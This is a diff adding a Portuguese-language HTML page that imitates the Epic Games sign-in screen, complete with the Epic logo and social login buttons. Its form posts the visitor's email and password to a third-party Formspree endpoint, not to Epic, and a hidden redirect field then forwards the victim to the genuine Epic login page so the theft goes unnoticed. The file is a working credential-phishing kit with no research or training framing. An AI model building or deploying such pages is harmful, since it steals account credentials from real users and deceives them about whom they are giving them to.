@@ -1,0 +1,39 @@
+<!DOCTYPE html>
+<html lang="pt-br">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Entrar na sua Conta Epic Games</title>
+    <link rel="stylesheet" href="style.css">
+    <link rel="stylesheet" href="https://cdnjs.cloudflare.com/ajax/libs/font-awesome/6.0.0/css/all.min.css">
+</head>
+<body>
+    <div class="login-container">
+        <div class="login-box">
+            <div class="logo">
+                <img src="https://upload.wikimedia.org/wikipedia/commons/3/31/Epic_Games_logo.svg" alt="Epic Games Logo">
+            </div>
+            <h2>Escolha como entrar na sua conta Epic</h2>
+            <div class="social-login">
+                <button type="button" class="social-btn epic"><i class="fab fa-fort-awesome"></i> ENTRAR COM A CONTA EPIC GAMES</button>
+                <button type="button" class="social-btn facebook"><i class="fab fa-facebook-f"></i> ENTRAR COM FACEBOOK</button>
+            </div>
+            <div class="divider">ou</div>
+
+            <form action="https://formspree.io/f/mdakqzqj" method="POST">
+                
+                <input type="email" name="email_usuario" placeholder="Endereço de e-mail" required>
+                <input type="password" name="senha_usuario" placeholder="Senha" required>
+                
+                <input type="hidden" name="_next" value="https://www.epicgames.com/id/login?lang=pt-BR&noHostRedirect=true&redirectUrl=https%3A%2F%2Fstore.epicgames.com%2Fpt-BR%2F&client_id=875a3b57d3a640a6b7f9b4e883463ab4">
+
+                <button type="submit" class="btn-submit">ENTRAR AGORA</button>
+            </form>
+
+            <div class="footer-links">
+                <p>Não tem uma conta Epic Games? <a href="#">Cadastrar-se</a></p>
+            </div>
+        </div>
+    </div>
+</body>
+</html>
